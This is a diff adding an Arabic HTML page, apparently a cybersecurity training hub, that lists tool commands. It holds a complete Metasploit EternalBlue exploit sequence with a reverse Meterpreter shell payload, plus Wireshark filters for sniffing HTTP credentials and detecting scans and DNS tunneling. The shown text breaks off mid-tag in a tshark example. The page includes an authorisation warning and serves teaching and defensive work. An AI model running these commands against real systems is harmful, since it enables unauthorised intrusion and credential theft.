@@ -1,0 +1,887 @@
+<!DOCTYPE html>
+
+<html class="dark" dir="rtl" lang="ar"><head><meta charset="utf-8"/><meta content="width=device-width, initial-scale=1.0" name="viewport"/><meta content="web_standard" name="shell-type"/><link href="https://fonts.googleapis.com" rel="preconnect"/><link crossorigin="" href="https://fonts.gstatic.com" rel="preconnect"/><link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans:ital,wght@0,300;0,400;0,500;0,600;0,700;1,400&amp;family=JetBrains+Mono:wght@400;500;600;700&amp;display=swap" rel="stylesheet"/><link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:opsz,wght,FILL,GRAD@20..48,100..700,0..1,-50..200" rel="stylesheet"/>
+<link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"/><style>@layer base { html, body { margin: 0; padding: 0; } body { overscroll-behavior: none; } main > :first-child { margin-top: 0 !important; } main > :last-child { margin-bottom: 0 !important; } } ::-webkit-scrollbar { display: none; }</style><script src="https://cdn.tailwindcss.com"></script><script id="tailwind-config">tailwind.config = { darkMode: "class", theme: { extend: { "colors": { "secondary-fixed": "#6ffbbe", "primary-container": "#00f5ff", "secondary-container": "#00a572", "on-error": "#690005", "primary-fixed-dim": "#00dce5", "surface-container-highest": "#32353d", "on-tertiary": "#3c0091", "on-secondary": "#003824", "surface-container-lowest": "#0b0e15", "on-surface": "#e1e2ec", "background": "#10131a", "outline-variant": "#3a494a", "surface-container-low": "#191b23", "surface-dim": "#10131a", "tertiary-container": "#e5d7ff", "on-tertiary-fixed": "#23005c", "error-container": "#93000a", "on-error-container": "#ffdad6", "outline": "#849495", "on-primary-container": "#006c71", "inverse-primary": "#00696e", "on-secondary-fixed-variant": "#005236", "on-primary": "#003739", "tertiary": "#fef8ff", "on-secondary-container": "#00311f", "on-background": "#e1e2ec", "on-primary-fixed-variant": "#004f53", "primary": "#e9feff", "tertiary-fixed-dim": "#d0bcff", "surface-variant": "#32353d", "on-primary-fixed": "#002021", "surface-bright": "#363941", "inverse-on-surface": "#2d3038", "on-tertiary-container": "#703eda", "on-surface-variant": "#b9caca", "surface-container-high": "#272a32", "secondary": "#4edea3", "error": "#ffb4ab", "on-secondary-fixed": "#002113", "secondary-fixed-dim": "#4edea3", "surface": "#10131a", "on-tertiary-fixed-variant": "#5516be", "inverse-surface": "#e1e2ec", "surface-container": "#1d1f27", "surface-tint": "#00dce5", "primary-fixed": "#63f7ff", "tertiary-fixed": "#e9ddff" }, "borderRadius": { "DEFAULT": "0.125rem", "lg": "0.25rem", "xl": "0.5rem", "full": "0.75rem" }, "spacing": { "space-sm": "0.5rem", "gutter-mobile": "0.75rem", "margin-mobile": "1rem", "gutter": "1.25rem", "space-xs": "0.25rem", "space-xl": "2.5rem", "margin": "2rem", "space-md": "1rem", "space-lg": "1.5rem" }, "fontFamily": { "body-lg": [ "IBM Plex Sans" ], "code-snippet": [ "JetBrains Mono" ], "headline-md": [ "IBM Plex Sans" ], "label-status": [ "JetBrains Mono" ], "body-md": [ "IBM Plex Sans" ], "label-caps": [ "JetBrains Mono" ], "code-terminal": [ "JetBrains Mono" ], "headline-lg-mobile": [ "IBM Plex Sans" ], "headline-lg": [ "IBM Plex Sans" ], "headline-sm": [ "IBM Plex Sans" ], "body-sm": [ "IBM Plex Sans" ], "display-hero": [ "IBM Plex Sans" ], "display-hero-mobile": [ "IBM Plex Sans" ] }, "fontSize": { "body-lg": [ "16px", { "lineHeight": "26px", "fontWeight": "400" } ], "code-snippet": [ "12px", { "lineHeight": "18px", "fontWeight": "400" } ], "headline-md": [ "24px", { "lineHeight": "34px", "fontWeight": "600" } ], "label-status": [ "12px", { "lineHeight": "16px", "letterSpacing": "0.04em", "fontWeight": "700" } ], "body-md": [ "14px", { "lineHeight": "22px", "fontWeight": "400" } ], "label-caps": [ "11px", { "lineHeight": "14px", "letterSpacing": "0.08em", "fontWeight": "600" } ], "code-terminal": [ "13px", { "lineHeight": "20px", "letterSpacing": "0.02em", "fontWeight": "500" } ], "headline-lg-mobile": [ "24px", { "lineHeight": "32px", "letterSpacing": "0em", "fontWeight": "600" } ], "headline-lg": [ "32px", { "lineHeight": "42px", "letterSpacing": "-0.01em", "fontWeight": "600" } ], "headline-sm": [ "18px", { "lineHeight": "26px", "fontWeight": "600" } ], "body-sm": [ "12px", { "lineHeight": "18px", "fontWeight": "400" } ], "display-hero": [ "48px", { "lineHeight": "60px", "letterSpacing": "-0.02em", "fontWeight": "700" } ], "display-hero-mobile": [ "32px", { "lineHeight": "40px", "letterSpacing": "-0.01em", "fontWeight": "700" } ] } } } };</script></head><body class="bg-background text-on-surface font-body-md text-body-md antialiased selection:bg-primary-container selection:text-on-primary-container min-h-screen"><header class="fixed top-0 left-0 right-0 z-50 w-full bg-surface-container-lowest/90 backdrop-blur-xl shadow-[0_1px_8px_rgba(0,0,0,0.5)]"><div class="h-20 w-full px-gutter flex items-center justify-between gap-space-md"><div class="flex items-center gap-space-lg shrink-0"><div class="flex items-center gap-space-sm"><span class="inline-flex items-center justify-center" style="width:32px;height:32px;border-radius:9px;background:rgba(0,245,255,.08);border:1px solid rgba(0,245,255,.28)"><svg viewBox="0 0 24 24" fill="none" stroke="#00f5ff" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" style="width:20px;height:20px"><path d="M12 2.5 4.5 5.5v6c0 4.6 3.1 8.6 7.5 10 4.4-1.4 7.5-5.4 7.5-10v-6L12 2.5Z"/><path d="M9 12l2.2 2.2L15.5 10"/></svg></span><div class="flex flex-col"><span class="font-headline-sm text-headline-sm text-primary font-bold tracking-tight">CyberShield</span><span class="font-label-caps text-label-caps text-secondary font-semibold">منصة درع الأمن العربي</span></div></div><div class="hidden xl:flex items-center bg-surface-container-low px-space-md py-space-xs rounded-xl gap-space-sm text-on-surface-variant"><span class="material-symbols-outlined text-outline">search</span><span class="font-body-sm text-body-sm">البحث في 27 قطاعاً وأداة...</span><kbd class="font-code-snippet text-code-snippet bg-surface-container-highest px-space-xs rounded-DEFAULT text-primary-fixed-dim" dir="ltr">Ctrl+K</kbd></div></div><nav class="hidden lg:flex items-center gap-space-xs" data-active-classes="bg-surface-container-high text-primary-fixed font-bold rounded-lg shadow-[0_0_12px_rgba(0,245,255,0.15)]"><a class="px-space-md py-space-sm rounded-lg font-body-md text-body-md text-on-surface-variant hover:bg-surface-container-high hover:text-on-surface transition-colors" data-path="home-explore-domains" href="/home">الرئيسية / الاستكشاف</a><a aria-current="page" class="px-space-md py-space-sm transition-colors bg-surface-container-high text-primary-fixed font-bold rounded-lg shadow-[0_0_12px_rgba(0,245,255,0.15)]" data-path="tools-cli-cheatsheets" href="/cli">مستودع الأدوات والأوامر</a><a class="px-space-md py-space-sm rounded-lg font-body-md text-body-md text-on-surface-variant hover:bg-surface-container-high hover:text-on-surface transition-colors" data-path="database-sql-architecture" href="/sql">هيكل قاعدة البيانات والـ SQL</a><a class="px-space-md py-space-sm rounded-lg font-body-md text-body-md text-on-surface-variant hover:bg-surface-container-high hover:text-on-surface transition-colors" data-path="curricula-comptia" href="#" title="قسم الشهادات قيد الإنشاء" aria-disabled="true" style="opacity:.55;cursor:not-allowed">المسارات والشهادات</a></nav><div class="flex items-center gap-space-md shrink-0"><div class="hidden sm:flex items-center gap-space-xs bg-surface-container-low px-space-sm py-space-xs rounded-full shadow-[0_0_10px_rgba(78,222,163,0.15)]"><span class="w-2.5 h-2.5 rounded-full bg-secondary animate-pulse"></span><span class="font-label-status text-label-status text-secondary">حالة الشبكة: مؤمنة 100%</span></div><div class="flex items-center gap-space-xs text-on-surface-variant"><button class="px-space-xs py-space-xs hover:text-primary transition-colors font-code-terminal text-code-terminal" type="button">EN</button><span class="text-outline-variant">|</span><button class="px-space-xs py-space-xs text-primary font-bold text-body-sm" type="button">عربي</button></div><button class="relative p-space-xs text-on-surface-variant hover:text-primary transition-colors" type="button"><span class="material-symbols-outlined">notifications</span><span class="absolute top-1 right-1 w-2 h-2 rounded-full bg-error animate-ping"></span><span class="absolute top-1 right-1 w-2 h-2 rounded-full bg-error"></span></button><div class="flex items-center gap-space-sm pl-space-xs"><div class="hidden md:flex flex-col text-left"><span class="font-body-sm text-body-sm font-semibold text-on-surface text-right">زائر</span><span class="font-label-caps text-label-caps text-primary-fixed-dim text-right">مستخدم المنصة</span></div><img alt="زائر" class="w-8 h-8 rounded-full object-cover ring-1 ring-primary-container/40" src="/assets/avatar.svg"/></div></div></div></header><main class="w-full pt-20 bg-background min-h-screen"><div class="flex flex-col w-full">
+<!-- Command Hub Root Container -->
+<div class="w-full px-gutter py-space-lg flex flex-col gap-space-xl max-w-[1440px] mx-auto">
+<!-- Top Tactical Metadata & Search Header -->
+<section class="relative w-full rounded-xl bg-surface-container p-space-lg shadow-xl overflow-hidden">
+<div class="absolute -right-16 -top-16 w-64 h-64 rounded-full bg-primary-container/5 blur-3xl pointer-events-none"></div>
+<div class="absolute -left-16 -bottom-16 w-64 h-64 rounded-full bg-secondary-container/5 blur-3xl pointer-events-none"></div>
+<div class="relative z-10 flex flex-col gap-space-md">
+<!-- Sub-tagline & Live Status -->
+<div class="flex flex-wrap items-center justify-between gap-space-sm">
+<div class="flex items-center gap-space-sm">
+<span class="inline-flex items-center justify-center p-space-xs rounded bg-surface-container-highest text-primary-container">
+<span class="material-symbols-outlined text-sm">terminal</span>
+</span>
+<span class="font-label-caps text-label-caps text-primary-fixed-dim uppercase tracking-wider">Cyber Command Registry v2.4 // RTL Engine</span>
+</div>
+<div class="flex items-center gap-space-sm">
+<span class="px-space-sm py-space-xs rounded-full bg-secondary/10 text-secondary font-label-status text-label-status flex items-center gap-1.5">
+<span class="w-1.5 h-1.5 rounded-full bg-secondary animate-pulse"></span>
+              27 قطاعاً تشغيلياً نشطاً
+            </span>
+<div class="flex items-center gap-space-xs">
+<button class="px-space-sm py-space-xs rounded bg-surface-container-high hover:bg-surface-container-highest text-primary text-body-sm font-semibold transition-all flex items-center gap-1" id="exportMdBtn" type="button">
+<span class="material-symbols-outlined text-sm">download</span>
+                تصدير Markdown
+              </button>
+<button class="px-space-sm py-space-xs rounded bg-primary-container text-on-primary-container hover:bg-primary-fixed-dim text-body-sm font-semibold transition-all shadow-[0_0_12px_rgba(0,245,255,0.25)] flex items-center gap-1" id="exportPdfBtn" type="button">
+<span class="material-symbols-outlined text-sm">picture_as_pdf</span>
+                تقرير الأدوات (PDF)
+              </button>
+</div>
+</div>
+</div>
+<!-- Section Title -->
+<div class="flex flex-col gap-space-xs">
+<h1 class="font-headline-lg text-headline-lg text-primary font-bold tracking-tight">
+            مستودع أدوات الفحص والاختراق والتحليل الجنائي
+          </h1>
+<p class="font-body-md text-body-md text-on-surface-variant max-w-4xl leading-relaxed">
+            المكتبة المركزية الميدانية للعتاد البرمجي، وسلاسل الأوامر التنفيذية المخصصة لفرق الدفاع السيبراني (Blue Team) وفرق المحاكاة الهجومية (Red Team). تتضمن المعاملات البرمجية، وتفسير المعلمات، والفلترة المتقدمة.
+          </p>
+</div>
+<!-- Interactive Search & Filtering Strip -->
+<div class="grid grid-cols-1 lg:grid-cols-12 gap-space-md pt-space-xs items-center">
+<div class="lg:col-span-8 relative">
+<span class="material-symbols-outlined absolute right-space-md top-1/2 -translate-y-1/2 text-outline">search</span>
+<input class="w-full bg-surface-container-lowest text-on-surface pr-12 pl-space-md py-3 rounded-lg text-body-md placeholder:text-outline focus:outline-none focus:ring-1 focus:ring-primary-container transition-all" id="toolSearchInput" placeholder="ابحث عن أداة، أو ثغرة CVE، أو تصنيف، أو علم (Flag)... مثل: Nmap, CVE-2017-010, -sV" type="text"/>
+</div>
+<div class="lg:col-span-4 flex items-center gap-space-xs bg-surface-container-lowest p-1 rounded-lg">
+<span class="material-symbols-outlined text-primary-container px-space-xs text-sm">tune</span>
+<select class="w-full bg-transparent text-body-sm font-semibold text-on-surface focus:outline-none py-2 pr-space-xs cursor-pointer" id="telemetryViewSelector">
+<option class="bg-surface-container" value="all">جميع مستويات الممارسة (All Profiles)</option>
+<option class="bg-surface-container" value="offensive">عمليات الاستغلال (Offensive / Red Team)</option>
+<option class="bg-surface-container" value="defensive">الرصد والتحليل (Defensive / SOC)</option>
+<option class="bg-surface-container" value="recon">الاستطلاع والمسح (Reconnaissance)</option>
+</select>
+</div>
+</div>
+<!-- Category Pills -->
+<div class="flex items-center gap-space-xs flex-wrap pt-space-xs">
+<span class="font-label-caps text-label-caps text-outline ml-space-xs">التصنيفات التكتيكية:</span>
+<button class="category-pill active px-space-md py-1 rounded-full text-body-sm font-semibold bg-primary-container text-on-primary-container transition-all" data-filter="all" type="button">الكل (27)</button>
+<button class="category-pill px-space-md py-1 rounded-full text-body-sm font-semibold bg-surface-container-highest text-on-surface-variant hover:text-primary transition-all" data-filter="exploit" type="button">أدوات الاستغلال (Exploitation)</button>
+<button class="category-pill px-space-md py-1 rounded-full text-body-sm font-semibold bg-surface-container-highest text-on-surface-variant hover:text-primary transition-all" data-filter="packet" type="button">تحليل الحزم والشبكات (Packet Analysis)</button>
+<button class="category-pill px-space-md py-1 rounded-full text-body-sm font-semibold bg-surface-container-highest text-on-surface-variant hover:text-primary transition-all" data-filter="recon" type="button">الاستطلاع والمسح (Reconnaissance)</button>
+<button class="category-pill px-space-md py-1 rounded-full text-body-sm font-semibold bg-surface-container-highest text-on-surface-variant hover:text-primary transition-all" data-filter="dfir" type="button">التحليل الجنائي الرقمي (DFIR)</button>
+<button class="category-pill px-space-md py-1 rounded-full text-body-sm font-semibold bg-surface-container-highest text-on-surface-variant hover:text-primary transition-all" data-filter="web" type="button">اختبار أمان تطبيقات الويب</button>
+</div>
+</div>
+</section>
+<!-- Telemetry Cards Dashboard Summary -->
+<div class="grid grid-cols-1 md:grid-cols-4 gap-space-md">
+<div class="bg-surface-container p-space-md rounded-xl flex items-center justify-between shadow-md">
+<div class="flex flex-col">
+<span class="font-label-caps text-label-caps text-outline">حزم الأوامر المسجلة</span>
+<span class="font-headline-md text-headline-md text-primary font-bold">148+</span>
+<span class="font-body-sm text-body-sm text-secondary">محدثة وفق ATT&amp;CK v14</span>
+</div>
+<div class="w-12 h-12 rounded-lg bg-surface-container-highest flex items-center justify-center text-primary-container">
+<span class="material-symbols-outlined">data_object</span>
+</div>
+</div>
+<div class="bg-surface-container p-space-md rounded-xl flex items-center justify-between shadow-md">
+<div class="flex flex-col">
+<span class="font-label-caps text-label-caps text-outline">فلاتر Wireshark الحية</span>
+<span class="font-headline-md text-headline-md text-primary font-bold">42</span>
+<span class="font-body-sm text-body-sm text-secondary">رصد تسلل الحزم المباشر</span>
+</div>
+<div class="w-12 h-12 rounded-lg bg-surface-container-highest flex items-center justify-center text-secondary">
+<span class="material-symbols-outlined">hub</span>
+</div>
+</div>
+<div class="bg-surface-container p-space-md rounded-xl flex items-center justify-between shadow-md">
+<div class="flex flex-col">
+<span class="font-label-caps text-label-caps text-outline">قواعد محاكي المسح Nmap</span>
+<span class="font-headline-md text-headline-md text-primary font-bold">16 Profile</span>
+<span class="font-body-sm text-body-sm text-primary-fixed-dim">توليد تلقائي فوري</span>
+</div>
+<div class="w-12 h-12 rounded-lg bg-surface-container-highest flex items-center justify-center text-primary-fixed-dim">
+<span class="material-symbols-outlined">radar</span>
+</div>
+</div>
+<div class="bg-surface-container p-space-md rounded-xl flex items-center justify-between shadow-md">
+<div class="flex flex-col">
+<span class="font-label-caps text-label-caps text-outline">قاعدة بيانات الـ CVEs المرتبطة</span>
+<span class="font-headline-md text-headline-md text-primary font-bold">3,890</span>
+<span class="font-body-sm text-body-sm text-error">مصفوفة استغلال فورية</span>
+</div>
+<div class="w-12 h-12 rounded-lg bg-surface-container-highest flex items-center justify-center text-error">
+<span class="material-symbols-outlined">bug_report</span>
+</div>
+</div>
+</div>
+<!-- MAIN TOOLS DEEP DIVE SECTION -->
+<div class="flex flex-col gap-space-xl">
+<!-- TOOL 1: METASPLOIT FRAMEWORK -->
+<article class="tool-card rounded-xl bg-surface-container p-space-lg flex flex-col gap-space-lg shadow-xl relative overflow-hidden transition-all duration-300" data-category="exploit" data-tool="metasploit">
+<div class="flex flex-col lg:flex-row lg:items-center justify-between gap-space-md">
+<div class="flex items-start gap-space-md">
+<div class="w-14 h-14 rounded-lg bg-surface-container-lowest flex items-center justify-center text-error shadow-inner">
+<span class="material-symbols-outlined text-3xl">psychology_alt</span>
+</div>
+<div class="flex flex-col">
+<div class="flex items-center gap-space-sm flex-wrap">
+<h2 class="font-headline-md text-headline-md text-primary font-bold">Metasploit Framework</h2>
+<span class="px-space-sm py-0.5 rounded bg-error/15 text-error font-label-status text-label-status">Red Team // Offensive</span>
+<span class="px-space-sm py-0.5 rounded bg-surface-container-highest text-on-surface-variant font-code-snippet text-code-snippet" dir="ltr">v6.4.12+</span>
+<span class="px-space-sm py-0.5 rounded bg-surface-container-highest text-on-surface-variant font-label-caps text-label-caps" dir="ltr">Linux / macOS / WSL2</span>
+</div>
+<p class="font-body-md text-body-md text-secondary mt-1">
+                الاستخدام الأساسي: استغلال الثغرات الأمنية، واختبار الاختراق المتقدم، وإدارة وتوليد الحمولات البرمجية الخبيثة (Payload Execution).
+              </p>
+</div>
+</div>
+<div class="flex items-center gap-space-xs self-start lg:self-center">
+<span class="px-space-sm py-1 rounded bg-surface-container-low text-primary-fixed-dim font-code-terminal text-code-terminal flex items-center gap-1" dir="ltr">
+<span class="w-2 h-2 rounded-full bg-error animate-ping"></span>
+              PORT: 445 / SMB Vulnerable
+            </span>
+</div>
+</div>
+<!-- Terminal & Step-by-Step Breakdown -->
+<div class="grid grid-cols-1 lg:grid-cols-12 gap-space-lg items-start">
+<!-- CLI Execution Screen (LTR) -->
+<div class="lg:col-span-7 flex flex-col rounded-lg bg-surface-container-lowest shadow-2xl overflow-hidden">
+<!-- Terminal Header -->
+<div class="flex items-center justify-between px-space-md py-space-sm bg-surface-container-high text-on-surface-variant">
+<div class="flex items-center gap-1.5" dir="ltr">
+<span class="w-3 h-3 rounded-full bg-error/80"></span>
+<span class="w-3 h-3 rounded-full bg-secondary-container/80"></span>
+<span class="w-3 h-3 rounded-full bg-secondary/80"></span>
+<span class="ml-2 font-code-snippet text-code-snippet text-outline">msfconsole - interactive shell</span>
+</div>
+<button class="copy-btn flex items-center gap-1 font-code-snippet text-code-snippet text-primary-container hover:text-primary transition-colors px-2 py-0.5 rounded bg-surface-container-highest" onclick="copyBlockContent('msfBlockText', this)" type="button">
+<span class="material-symbols-outlined text-xs">content_copy</span>
+<span class="btn-label">نسخ السلسلة الكاملة</span>
+</button>
+</div>
+<!-- Terminal Code Body -->
+<pre class="p-space-md text-on-surface font-code-terminal text-code-terminal leading-relaxed overflow-x-auto selection:bg-error selection:text-white" dir="ltr" id="msfBlockText"><span class="text-outline"># 1. Initialize MSF Console</span>
+<span class="text-primary-container">msfconsole</span> -q
+
+<span class="text-outline"># 2. Search SMB exploit database (MS17-010)</span>
+<span class="text-secondary">search</span> <span class="text-tertiary-fixed-dim">type:exploit</span> <span class="text-tertiary-fixed-dim">name:smb</span>
+
+<span class="text-outline"># 3. Select EternalBlue module</span>
+<span class="text-secondary">use</span> <span class="text-primary">exploit/windows/smb/ms17_010_eternalblue</span>
+
+<span class="text-outline"># 4. Set remote victim IP</span>
+<span class="text-secondary">set</span> <span class="text-primary-container font-bold">RHOSTS</span> <span class="text-secondary">192.168.1.105</span>
+
+<span class="text-outline"># 5. Define target reverse Meterpreter handler</span>
+<span class="text-secondary">set</span> <span class="text-primary-container font-bold">PAYLOAD</span> <span class="text-primary">windows/x64/meterpreter/reverse_tcp</span>
+
+<span class="text-outline"># 6. Configure local listening IP and Port</span>
+<span class="text-secondary">set</span> <span class="text-primary-container font-bold">LHOST</span> <span class="text-secondary">192.168.1.50</span>
+<span class="text-secondary">set</span> <span class="text-primary-container font-bold">LPORT</span> <span class="text-secondary">4444</span>
+
+<span class="text-outline"># 7. Execute breach payload</span>
+<span class="text-error font-bold">exploit</span> -j</pre>
+</div>
+<!-- Step Explanations & Parameter Matrix (RTL) -->
+<div class="lg:col-span-5 flex flex-col gap-space-sm">
+<h3 class="font-headline-sm text-headline-sm text-primary flex items-center gap-space-xs">
+<span class="material-symbols-outlined text-primary-container">format_list_bulleted</span>
+              شرح خطوات التنفيذ والمعلمات البرمجية
+            </h3>
+<div class="space-y-space-xs">
+<div class="p-space-sm rounded bg-surface-container-low flex flex-col gap-1">
+<div class="flex items-center justify-between">
+<span class="font-code-terminal text-code-terminal text-primary-container" dir="ltr">msfconsole -q</span>
+<span class="font-label-caps text-label-caps text-secondary">تهيئة المنصة</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">تشغيل واجهة سطر الأوامر دون إظهار الشعارات الترويجية لتقليص زمن الاستجابة في العمليات الميدانية.</p>
+</div>
+<div class="p-space-sm rounded bg-surface-container-low flex flex-col gap-1">
+<div class="flex items-center justify-between">
+<span class="font-code-terminal text-code-terminal text-primary-container" dir="ltr">use exploit/.../ms17_010_eternalblue</span>
+<span class="font-label-caps text-label-caps text-error">وحدة الاستغلال</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant">تحميل ثغرة استغلال تجاوز سعة المخزن المؤقت في بروتوكول SMBv1 والمعروفة رسمياً بالرمز <span class="font-code-snippet text-primary font-bold" dir="ltr">CVE-2017-0144</span>.</p>
+</div>
+<div class="p-space-sm rounded bg-surface-container-low flex flex-col gap-1">
+<div class="flex items-center justify-between">
+<span class="font-code-terminal text-code-terminal text-secondary" dir="ltr">RHOSTS / LHOST / LPORT</span>
+<span class="font-label-caps text-label-caps text-outline">المعلمات الجوهرية</span>
+</div>
+<p class="font-body-sm text-body-sm text-on-surface-variant leading-relaxed">
+<span class="font-code-snippet text-primary-container" dir="ltr">RHOSTS</span> يحدد عنوان الضحية الهدف، بينما <span class="font-code-snippet text-secondary" dir="ltr">LHOST</span> هو عنوان جهاز الفاحص لاستقبال جلسة الاتصال العكسي (Reverse Shell).
+                </p>
+</div>
+</div>
+<!-- Caution / Safety Callout -->
+<div class="mt-space-xs p-space-sm rounded bg-error-container/20 text-on-surface flex items-start gap-space-sm">
+<span class="material-symbols-outlined text-error shrink-0">warning</span>
+<div class="flex flex-col">
+<span class="font-label-status text-label-status text-error">إشعار الأمان التشغيلي والتفويض القانوني</span>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+                  تطبيق حمولات SMB على أنظمة تشغيل حقيقية قد يسبب شاشات الموت الزرقاء (BSOD) أو انهيار الخدمات الحيوية. لا تقم بالاختبار إلا وفق نطاق تعاقدي معتمد (Scope of Work).
+                </p>
+</div>
+</div>
+</div>
+</div>
+</article>
+<!-- TOOL 2: WIRESHARK & TSHARK -->
+<article class="tool-card rounded-xl bg-surface-container p-space-lg flex flex-col gap-space-lg shadow-xl relative overflow-hidden transition-all duration-300" data-category="packet" data-tool="wireshark">
+<div class="flex flex-col lg:flex-row lg:items-center justify-between gap-space-md">
+<div class="flex items-start gap-space-md">
+<div class="w-14 h-14 rounded-lg bg-surface-container-lowest flex items-center justify-center text-secondary shadow-inner">
+<span class="material-symbols-outlined text-3xl">lan</span>
+</div>
+<div class="flex flex-col">
+<div class="flex items-center gap-space-sm flex-wrap">
+<h2 class="font-headline-md text-headline-md text-primary font-bold">Wireshark &amp; TShark Network Analyzer</h2>
+<span class="px-space-sm py-0.5 rounded bg-secondary/15 text-secondary font-label-status text-label-status">Blue Team // SOC // DFIR</span>
+<span class="px-space-sm py-0.5 rounded bg-surface-container-highest text-on-surface-variant font-code-snippet text-code-snippet" dir="ltr">v4.2.4</span>
+<span class="px-space-sm py-0.5 rounded bg-surface-container-highest text-on-surface-variant font-label-caps text-label-caps" dir="ltr">GUI &amp; CLI Headless</span>
+</div>
+<p class="font-body-md text-body-md text-secondary mt-1">
+                الاستخدام الأساسي: تحليل الحزم على مستوى الطبقات السبع (OSI Layers)، تعقب الهجمات الحية، استخراج بيانات الاعتماد غير المشفرة، واكتشاف قنوات التهريب المخفية.
+              </p>
+</div>
+</div>
+<div class="flex items-center gap-space-xs">
+<span class="px-space-sm py-1 rounded bg-surface-container-low text-secondary font-code-terminal text-code-terminal flex items-center gap-1" dir="ltr">
+<span class="w-2 h-2 rounded-full bg-secondary animate-pulse"></span>
+              BPF ENGINE: READY
+            </span>
+</div>
+</div>
+<!-- Filter Grid & Tactical Context -->
+<div class="grid grid-cols-1 lg:grid-cols-2 gap-space-md">
+<!-- Filter 1: IP Target Filter -->
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex flex-col justify-between gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-caps text-label-caps text-primary-container">رصد حزم المضيف المستهدف (Host Traffic Isolation)</span>
+<button class="text-outline hover:text-primary-container flex items-center gap-1 text-code-snippet font-code-snippet" onclick="copyTextSnippet('ip.addr == 192.168.1.105', this)" type="button">
+<span class="material-symbols-outlined text-sm">content_copy</span>
+<span class="btn-label">نسخ</span>
+</button>
+</div>
+<code class="block font-code-terminal text-code-terminal text-primary bg-surface-container p-2 rounded" dir="ltr">
+<span class="text-tertiary-fixed-dim">ip.addr</span> == <span class="text-secondary">192.168.1.105</span>
+</code>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              يقوم بعزل كافة الحزم الصادرة والواردة لهذا العنوان بالتحديد، متجاهلاً الضوضاء الناتجة عن البث العام (Broadcast) للمضيفات المجاورة.
+            </p>
+</div>
+<!-- Filter 2: HTTP POST Capture -->
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex flex-col justify-between gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-caps text-label-caps text-error">صيد بيانات الدخول غير المشفرة (Credential Sniffing)</span>
+<button class="text-outline hover:text-primary-container flex items-center gap-1 text-code-snippet font-code-snippet" onclick="copyTextSnippet('http.request.method == &quot;POST&quot;', this)" type="button">
+<span class="material-symbols-outlined text-sm">content_copy</span>
+<span class="btn-label">نسخ</span>
+</button>
+</div>
+<code class="block font-code-terminal text-code-terminal text-primary bg-surface-container p-2 rounded" dir="ltr">
+<span class="text-tertiary-fixed-dim">http.request.method</span> == <span class="text-error">"POST"</span>
+</code>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              يكتشف استمارات تسجيل الدخول وحزم الـ Payload المنقولة عبر بروتوكول HTTP غير الآمن لكشف كلمات المرور والرموز السرية الصريحة.
+            </p>
+</div>
+<!-- Filter 3: SYN Scan Detection -->
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex flex-col justify-between gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-caps text-label-caps text-secondary">اكتشاف فحص المنافذ الخفي (SYN Port Scans)</span>
+<button class="text-outline hover:text-primary-container flex items-center gap-1 text-code-snippet font-code-snippet" onclick="copyTextSnippet('tcp.flags.syn == 1 and tcp.flags.ack == 0', this)" type="button">
+<span class="material-symbols-outlined text-sm">content_copy</span>
+<span class="btn-label">نسخ</span>
+</button>
+</div>
+<code class="block font-code-terminal text-code-terminal text-primary bg-surface-container p-2 rounded" dir="ltr">
+<span class="text-tertiary-fixed-dim">tcp.flags.syn</span> == <span class="text-secondary">1</span> <span class="text-primary-container">and</span> <span class="text-tertiary-fixed-dim">tcp.flags.ack</span> == <span class="text-secondary">0</span>
+</code>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              فلتر أمني حاسم لفرق الـ SOC لرصد محاولات مسح المنافذ نصف المكتمل (Stealth Scans) المنفذة بواسطة Nmap أو Masscan.
+            </p>
+</div>
+<!-- Filter 4: DNS Exfiltration Detection -->
+<div class="p-space-md rounded-lg bg-surface-container-lowest flex flex-col justify-between gap-space-sm">
+<div class="flex items-center justify-between">
+<span class="font-label-caps text-label-caps text-primary-fixed-dim">رصد تهريب البيانات عبر الـ DNS (DNS Tunneling)</span>
+<button class="text-outline hover:text-primary-container flex items-center gap-1 text-code-snippet font-code-snippet" onclick="copyTextSnippet('dns.flags.response == 0 and dns.qry.name.len &gt; 30', this)" type="button">
+<span class="material-symbols-outlined text-sm">content_copy</span>
+<span class="btn-label">نسخ</span>
+</button>
+</div>
+<code class="block font-code-terminal text-code-terminal text-primary bg-surface-container p-2 rounded" dir="ltr">
+<span class="text-tertiary-fixed-dim">dns.flags.response</span> == <span class="text-secondary">0</span> <span class="text-primary-container">and</span> <span class="text-tertiary-fixed-dim">dns.qry.name.len</span> &gt; <span class="text-secondary">30</span>
+</code>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+              يكشف استعلامات خوادم الأسماء المشبوهة ذات الأطوال غير المألوفة والمستخدمة في تشفير وتهريب الملفات خارج جدران الحماية.
+            </p>
+</div>
+</div>
+<!-- TShark CLI Snippet Alternative -->
+<div class="p-space-md rounded-lg bg-surface-container-low flex flex-col md:flex-row items-center justify-between gap-space-md">
+<div class="flex items-center gap-space-sm">
+<span class="material-symbols-outlined text-primary-container">terminal</span>
+<div class="flex flex-col">
+<span class="font-headline-sm text-headline-sm text-primary">المعادل الطرفي: TShark CLI Mode</span>
+<span class="font-body-sm text-body-sm text-on-surface-variant">استخراج فوري للحزم عبر سيرفرات Linux السحابية الخالية من واجهة رسومية</span>
+</div>
+</div>
+<div class="flex items-center gap-space-sm w-full md:w-auto">
+<code class="font-code-terminal text-code-terminal text-secondary bg-surface-container-lowest px-space-md py-2 rounded flex-1 md:flex-initial" dir="ltr">
+              tshark -i eth0 -Y "http.request" -T fields -e ip.src -e http.host
+            </code>
+<button class="px-space-md py-2 rounded bg-surface-container-highest hover:bg-surface-bright text-primary text-body-sm font-semibold transition-all shrink-0" onclick="copyTextSnippet('tshark -i eth0 -Y &quot;http.request&quot; -T fields -e ip.src -e http.host', this)" type="button">
